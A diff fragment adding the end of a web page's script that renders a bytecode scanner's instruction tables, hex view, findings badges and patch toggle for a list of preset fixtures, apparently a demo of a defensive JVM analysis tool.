+        document.getElementById('cpDelta').textContent = showPatched
+          ? 'Constant Pool: +8 entries (SecurityException.<init> + msg)'
+          : 'JVMS Major 61 (JDK 17/21/25)';
+        const insns = showPatched ? PATCHED_STUB_INSNS(fx.target.split('.')[0], fx.target.split('.')[1] || 'run', fx.rules) : fx.insns;
+        tbl.innerHTML = '<thead><tr><th>PC</th><th>Hex</th><th>Mnemonic</th><th>Resolved Constant-Pool Operand</th></tr></thead><tbody>'
+          + insns.map(ins => `<tr class="${ins.patched?'row-patched':(ins.bad?'row-danger':'')}"><td>${ins.pc}</td><td>${esc(ins.hex)}</td><td><strong>${esc(ins.op)}</strong></td><td>${esc(ins.arg)}</td></tr>`).join('')
+          + '</tbody>';
+        hexBox.innerHTML = insns.map(ins => `<span class="hex-tok ${ins.patched?'good':(ins.bad?'bad':'')}">${esc(ins.hex)}</span>`).join(' ');
+      }
+
+      const fBox = document.getElementById('findingsBox');
+      if (!fx.atk) {
+        fBox.innerHTML = `<span class="pill pill-green">CLEAN ALLOW</span><div style="margin-top:.45rem;font-family:var(--mono);font-size:.8rem;color:#6ee7b7">${esc(fx.finding)}</div>`;
+      } else {
+        fBox.innerHTML = `<span class="pill pill-red">${esc(fx.rules)}</span>`
+          + (showPatched ? '<span class="pill pill-green">LIVE -Xverify:all NEUTRALIZED</span>' : '<span class="pill pill-amber">SARIF 2.1.0 ERROR</span>')
+          + `<div style="margin-top:.45rem;font-family:var(--mono);font-size:.8rem;color:#e2e8f0">${esc(fx.finding)}</div>`;
+      }
+    }
+
+    const listEl = document.getElementById('presetList');
+    FIXTURES.forEach((fx, idx) => {
+      const btn = document.createElement('button');
+      btn.type = 'button';
+      btn.className = 'preset-btn' + (idx === activeIdx ? ' active' : '');
+      btn.innerHTML = `<span class="pid ${fx.atk?'pid-atk':'pid-cln'}">${fx.id}</span><strong>${esc(fx.name)}</strong><span class="pdesc">${esc(fx.target)}</span>`;
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('.preset-btn').forEach(b => b.classList.remove('active'));
+        btn.classList.add('active');
+        activeIdx = idx;
+        patchApplied = false;
+        renderActive();
+      });
+      listEl.appendChild(btn);
+    });
+
+    document.getElementById('patchToggleBtn').addEventListener('click', () => {
+      patchApplied = !patchApplied;
+      renderActive();
+    });
+
+    renderActive();
+  })();
+  </script>
+</body>
+</html>
